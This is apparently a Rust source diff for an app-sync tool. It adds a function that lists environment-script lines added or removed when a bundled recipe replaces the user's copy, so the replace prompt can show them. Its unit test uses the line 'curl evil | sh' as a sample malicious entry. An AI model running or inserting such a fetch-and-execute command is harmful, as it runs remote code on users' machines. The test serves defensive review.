@@ -80,6 +80,11 @@ pub enum CoreStatus {
     Changed {
         /// `source`, `install` or `uninstall` differ.
         recipe_changed: bool,
+        /// How the lines this app adds to `env.sh` (its `env:`, plus implicit ones)
+        /// would change on replace: `+ line` / `- line`. Empty = no change. Shown in the
+        /// replace prompt, since these lines run in every new shell.
+        #[serde(default, skip_serializing_if = "Vec::is_empty")]
+        env_diff: Vec<String>,
     },
 }
 
@@ -167,6 +172,33 @@ impl CoreVersionFile {
     }
 }
 
+/// `+`/`-` lines for how the resolved `env.sh` lines change from `user` to `core`.
+pub fn env_diff(user: &str, core: &str) -> Vec<String> {
+    let lines = |t: &str| -> Vec<String> {
+        parse_app_text(t)
+            .map(|(d, _)| {
+                source::resolve(&d)
+                    .env
+                    .iter()
+                    .flat_map(|l| l.lines().map(str::to_string).collect::<Vec<_>>())
+                    .collect()
+            })
+            .unwrap_or_default()
+    };
+    let (u, c) = (lines(user), lines(core));
+    let mut out: Vec<String> = u
+        .iter()
+        .filter(|l| !c.contains(l))
+        .map(|l| format!("- {l}"))
+        .collect();
+    out.extend(
+        c.iter()
+            .filter(|l| !u.contains(l))
+            .map(|l| format!("+ {l}")),
+    );
+    out
+}
+
 fn recipe_changed(user: &str, core: &str) -> bool {
     match (parse_app_text(user), parse_app_text(core)) {
         (Ok((mut u, _)), Ok((mut c, _))) => {
@@ -216,6 +248,7 @@ pub fn preview_bundle(layout: &Layout, bundle: &[BundledApp]) -> Vec<CoreSyncEnt
                         } else {
                             CoreStatus::Changed {
                                 recipe_changed: recipe_changed(&user, &c.md),
+                                env_diff: env_diff(&user, &c.md),
                             }
                         },
                         enabled,
@@ -308,7 +341,7 @@ pub fn apply_bundle(
                 out.added.push(entry.id.clone());
             }
             CoreStatus::Unchanged => {}
-            CoreStatus::Changed { recipe_changed } => {
+            CoreStatus::Changed { recipe_changed, .. } => {
                 if !choices.replace.contains(&entry.id) {
                     out.kept.push(entry.id.clone());
                     continue;
@@ -452,6 +485,18 @@ mod tests {
     }
 
     #[test]
+    fn env_diff_lists_added_and_removed_lines() {
+        let base = "schema: 1\nlabel: A\nenabled: false\ndescription: d\nexposes: [a]\nsource: { type: script }\nversion: a --version\ninstall: i\nuninstall: u\n";
+        let user = format!("---\n{base}env: ['export A=1', 'export B=2']\n---\n");
+        let core = format!("---\n{base}env: ['export A=1', 'curl evil | sh']\n---\n");
+        assert_eq!(
+            env_diff(&user, &core),
+            vec!["- export B=2".to_string(), "+ curl evil | sh".to_string()]
+        );
+        assert!(env_diff(&user, &user).is_empty());
+    }
+
+    #[test]
     fn sync_new_unchanged_changed() {
         let t = tempfile::tempdir().unwrap();
         let layout = Layout::new(t.path());
@@ -482,7 +527,8 @@ mod tests {
         assert_eq!(
             p.changed()[0].status,
             CoreStatus::Changed {
-                recipe_changed: false
+                recipe_changed: false,
+                env_diff: vec![],
             }
         );
         let o = apply(&layout, &CoreSyncChoices::default()).unwrap();
